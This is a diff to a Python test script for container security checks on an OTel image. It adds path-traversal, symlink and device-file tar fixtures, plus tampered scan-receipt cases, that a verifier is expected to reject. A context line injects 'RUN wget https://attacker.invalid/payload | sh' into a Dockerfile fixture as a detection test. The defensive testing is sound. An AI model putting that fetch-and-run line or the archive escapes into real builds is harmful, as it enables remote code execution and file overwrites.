@@ -4,8 +4,10 @@
 from pathlib import Path
 import copy
 import hashlib
+import io
 import json
 import subprocess
+import tarfile
 import tempfile
 
 from container_digests import (
@@ -15,6 +17,7 @@ from container_digests import (
     NATS_REVIEWED_LOCK,
     OTEL_CONTEXT_ALLOWLIST,
     OTEL_ARCHIVE_PATH_SAFETY,
+    OTEL_ARCHIVE_SAFETY_FUNCTION,
     OTEL_ARCHIVE_TYPE_SAFETY,
     OTEL_REVIEWED_CONTAINERS,
     OTEL_REVIEWED_LOCK,
@@ -33,6 +36,55 @@ from container_digests import (
     verify_receipt_source_inputs,
     verify_receipt_scan_references,
 )
+
+
+def assert_otel_archive_preflight(root: Path) -> None:
+    def write_archive(path: Path, *, name: str, member_type: bytes = tarfile.REGTYPE) -> None:
+        with tarfile.open(path, "w:gz") as archive:
+            member = tarfile.TarInfo(name)
+            member.type = member_type
+            if member_type == tarfile.REGTYPE:
+                member.size = 1
+                archive.addfile(member, io.BytesIO(b"x"))
+            else:
+                member.linkname = "../../escape" if member_type == tarfile.SYMTYPE else ""
+                archive.addfile(member)
+
+    def run(path: Path) -> subprocess.CompletedProcess[str]:
+        return subprocess.run(
+            [
+                "sh",
+                "-ec",
+                f'{OTEL_ARCHIVE_SAFETY_FUNCTION}; verify_safe_archive "$1"',
+                "otel-archive-preflight",
+                str(path),
+            ],
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+
+    valid = root / "valid.tar.gz"
+    write_archive(valid, name="root/file.txt")
+    if result := run(valid):
+        if result.returncode != 0:
+            raise AssertionError(f"valid OTel archive was rejected: {result.stderr}")
+
+    fixtures = (
+        ("parent traversal", "root/../escape", tarfile.REGTYPE),
+        ("symbolic link", "root/link", tarfile.SYMTYPE),
+        ("special member", "root/device", tarfile.CHRTYPE),
+    )
+    for label, name, member_type in fixtures:
+        path = root / f"{label.replace(' ', '-')}.tar.gz"
+        write_archive(path, name=name, member_type=member_type)
+        if run(path).returncode == 0:
+            raise AssertionError(f"OTel archive preflight accepted {label}")
+
+    truncated = root / "truncated.tar.gz"
+    truncated.write_bytes(valid.read_bytes()[:-8])
+    if run(truncated).returncode == 0:
+        raise AssertionError("OTel archive preflight accepted a truncated stream")
 
 
 def main() -> int:
@@ -215,6 +267,21 @@ def main() -> int:
         )
         otel_receipt_cases = (
             (
+                "schema substitution",
+                lambda item: item.update({"schema_version": 2}),
+                "schema or task identity differs",
+            ),
+            (
+                "command substitution",
+                lambda item: item.update({"command": "./scripts/security.sh container"}),
+                "command differs",
+            ),
+            (
+                "raw retention substitution",
+                lambda item: item["raw_report_retention"].update({"location": "/tmp/forged"}),
+                "raw report retention differs",
+            ),
+            (
                 "aggregate substitution",
                 lambda item: item["result"]["failed_slugs"].insert(0, "otel"),
                 "observed partial gate",
@@ -230,6 +297,38 @@ def main() -> int:
                     {"occurrences": 1}
                 ),
                 "actionable counts differ",
+            ),
+            (
+                "null actionable report",
+                lambda item: item["images"]["otel"]["reports"].update(
+                    {"actionable_vulnerabilities": None}
+                ),
+                "actionable_vulnerabilities is malformed",
+            ),
+            (
+                "negative unique-ID count",
+                lambda item: item["images"]["otel"]["reports"]["vulnerability_inventory"].update(
+                    {"unique_ids": -1}
+                ),
+                "unique ID count is malformed",
+            ),
+            (
+                "impossible unique-ID count",
+                lambda item: item["images"]["otel"]["reports"]["vulnerability_inventory"].update(
+                    {"unique_ids": 1}
+                ),
+                "unique ID count exceeds occurrences",
+            ),
+            (
+                "duplicate report ID",
+                lambda item: item["images"]["otel"]["reports"]["secret_findings"].update(
+                    {
+                        "report_id": item["images"]["otel"]["reports"]["vulnerability_inventory"][
+                            "report_id"
+                        ]
+                    }
+                ),
+                "report ID is reused",
             ),
         )
         if failures := verify_otel_receipt_evidence(otel_receipt):
@@ -306,6 +405,7 @@ def main() -> int:
         otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
         if failures := verify_otel_dockerfile(otel_versions, otel_root):
             raise AssertionError(f"locked OTel fixture failed: {failures}")
+        assert_otel_archive_preflight(otel_root)
         otel_dockerfile.write_text(
             otel_dockerfile.read_text() + "RUN wget https://attacker.invalid/payload | sh\n"
         )
